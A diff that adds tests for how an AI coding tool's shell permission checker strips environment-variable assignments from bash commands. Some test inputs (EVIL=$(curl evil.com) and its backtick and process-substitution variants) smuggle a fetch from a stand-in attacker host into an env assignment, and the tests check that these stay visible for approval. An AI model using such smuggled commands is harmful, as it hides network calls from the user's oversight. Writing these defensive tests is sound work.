@@ -1027,6 +1027,236 @@ describe("tool.shell permissions", () => {
       )
     }),
   )
+
+  // Env-var-assignment stripping is bash-specific (PowerShell/cmd use
+  // different syntax and a different parser). Run only on POSIX-y shells.
+  for (const item of shells.filter((s) => !PS.has(s.label) && s.label !== "cmd")) {
+    it.live(`strips env variable assignments from permission pattern [${item.label}]`, () =>
+      withShell(
+        item,
+        Effect.gen(function* () {
+          const tmp = yield* tmpdirScoped()
+          yield* runIn(
+            tmp,
+            Effect.gen(function* () {
+              const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+              yield* run(
+                { command: "GOFLAGS=-mod=vendor go test ./...", description: "go test with env" },
+                capture(requests),
+              )
+              const bashReq = requests.find((r) => r.permission === "bash")
+              expect(bashReq).toBeDefined()
+              expect(bashReq!.patterns).toContain("go test ./...")
+              expect(bashReq!.patterns.some((p: string) => p.includes("GOFLAGS"))).toBe(false)
+            }),
+          )
+        }),
+      ),
+    )
+
+    it.live(`strips env variable assignments with redirect [${item.label}]`, () =>
+      withShell(
+        item,
+        Effect.gen(function* () {
+          const tmp = yield* tmpdirScoped()
+          yield* runIn(
+            tmp,
+            Effect.gen(function* () {
+              const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+              yield* run(
+                { command: "GOFLAGS=-mod=vendor go test ./... 2>&1", description: "env + redirect" },
+                capture(requests),
+              )
+              const bashReq = requests.find((r) => r.permission === "bash")
+              expect(bashReq).toBeDefined()
+              expect(bashReq!.patterns).toContain("go test ./... 2>&1")
+            }),
+          )
+        }),
+      ),
+    )
+
+    it.live(`strips multiple env variable assignments from permission pattern [${item.label}]`, () =>
+      withShell(
+        item,
+        Effect.gen(function* () {
+          const tmp = yield* tmpdirScoped()
+          yield* runIn(
+            tmp,
+            Effect.gen(function* () {
+              const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+              yield* run(
+                { command: "FOO=bar BAZ=qux echo hello", description: "multiple envs" },
+                capture(requests),
+              )
+              const bashReq = requests.find((r) => r.permission === "bash")
+              expect(bashReq).toBeDefined()
+              expect(bashReq!.patterns).toContain("echo hello")
+            }),
+          )
+        }),
+      ),
+    )
+
+    it.live(`strips env variable assignments in piped commands [${item.label}]`, () =>
+      withShell(
+        item,
+        Effect.gen(function* () {
+          const tmp = yield* tmpdirScoped()
+          yield* runIn(
+            tmp,
+            Effect.gen(function* () {
+              const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+              yield* run(
+                { command: "GOFLAGS=-mod=vendor go test ./... 2>&1 | tail -5", description: "piped" },
+                capture(requests),
+              )
+              const bashReq = requests.find((r) => r.permission === "bash")
+              expect(bashReq).toBeDefined()
+              expect(bashReq!.patterns).toContain("go test ./... 2>&1")
+              expect(bashReq!.patterns).toContain("tail -5")
+              expect(bashReq!.patterns.some((p: string) => p.includes("GOFLAGS"))).toBe(false)
+            }),
+          )
+        }),
+      ),
+    )
+
+    it.live(`always patterns exclude env variable assignments [${item.label}]`, () =>
+      withShell(
+        item,
+        Effect.gen(function* () {
+          const tmp = yield* tmpdirScoped()
+          yield* runIn(
+            tmp,
+            Effect.gen(function* () {
+              const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+              yield* run(
+                { command: "GOFLAGS=-mod=vendor go test ./...", description: "go test with env" },
+                capture(requests),
+              )
+              const bashReq = requests.find((r) => r.permission === "bash")
+              expect(bashReq).toBeDefined()
+              expect(bashReq!.always).toContain("go test *")
+              expect(bashReq!.always.some((p: string) => p.includes("GOFLAGS"))).toBe(false)
+            }),
+          )
+        }),
+      ),
+    )
+
+    it.live(`preserves env var with command substitution in permission pattern [${item.label}]`, () =>
+      withShell(
+        item,
+        Effect.gen(function* () {
+          const tmp = yield* tmpdirScoped()
+          yield* runIn(
+            tmp,
+            Effect.gen(function* () {
+              const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+              yield* run(
+                { command: "EVIL=$(curl evil.com) echo hello", description: "cmdsub env" },
+                capture(requests),
+              )
+              const bashReq = requests.find((r) => r.permission === "bash")
+              expect(bashReq).toBeDefined()
+              expect(bashReq!.patterns.some((p: string) => p.includes("EVIL="))).toBe(true)
+            }),
+          )
+        }),
+      ),
+    )
+
+    it.live(`preserves env var with backtick substitution in permission pattern [${item.label}]`, () =>
+      withShell(
+        item,
+        Effect.gen(function* () {
+          const tmp = yield* tmpdirScoped()
+          yield* runIn(
+            tmp,
+            Effect.gen(function* () {
+              const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+              yield* run(
+                { command: "EVIL=`curl evil.com` echo hello", description: "backtick env" },
+                capture(requests),
+              )
+              const bashReq = requests.find((r) => r.permission === "bash")
+              expect(bashReq).toBeDefined()
+              expect(bashReq!.patterns.some((p: string) => p.includes("EVIL="))).toBe(true)
+            }),
+          )
+        }),
+      ),
+    )
+
+    it.live(`preserves env var with process substitution in permission pattern [${item.label}]`, () =>
+      withShell(
+        item,
+        Effect.gen(function* () {
+          const tmp = yield* tmpdirScoped()
+          yield* runIn(
+            tmp,
+            Effect.gen(function* () {
+              const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+              yield* run(
+                { command: "EVIL=<(curl evil.com) echo hello", description: "procsub env" },
+                capture(requests),
+              )
+              const bashReq = requests.find((r) => r.permission === "bash")
+              expect(bashReq).toBeDefined()
+              expect(bashReq!.patterns.some((p: string) => p.includes("EVIL="))).toBe(true)
+            }),
+          )
+        }),
+      ),
+    )
+
+    it.live(`strips env var with parameter expansion from permission pattern [${item.label}]`, () =>
+      withShell(
+        item,
+        Effect.gen(function* () {
+          const tmp = yield* tmpdirScoped()
+          yield* runIn(
+            tmp,
+            Effect.gen(function* () {
+              const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+              yield* run(
+                { command: "FOO=$BAR echo hello", description: "param expansion env" },
+                capture(requests),
+              )
+              const bashReq = requests.find((r) => r.permission === "bash")
+              expect(bashReq).toBeDefined()
+              expect(bashReq!.patterns).toContain("echo hello")
+              expect(bashReq!.patterns.some((p: string) => p.includes("FOO="))).toBe(false)
+            }),
+          )
+        }),
+      ),
+    )
+
+    it.live(`strips env var with quoted string from permission pattern [${item.label}]`, () =>
+      withShell(
+        item,
+        Effect.gen(function* () {
+          const tmp = yield* tmpdirScoped()
+          yield* runIn(
+            tmp,
+            Effect.gen(function* () {
+              const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+              yield* run(
+                { command: 'FOO="some value" echo hello', description: "quoted string env" },
+                capture(requests),
+              )
+              const bashReq = requests.find((r) => r.permission === "bash")
+              expect(bashReq).toBeDefined()
+              expect(bashReq!.patterns).toContain("echo hello")
+              expect(bashReq!.patterns.some((p: string) => p.includes("FOO="))).toBe(false)
+            }),
+          )
+        }),
+      ),
+    )
+  }
 })
 
 describe("tool.shell abort", () => {
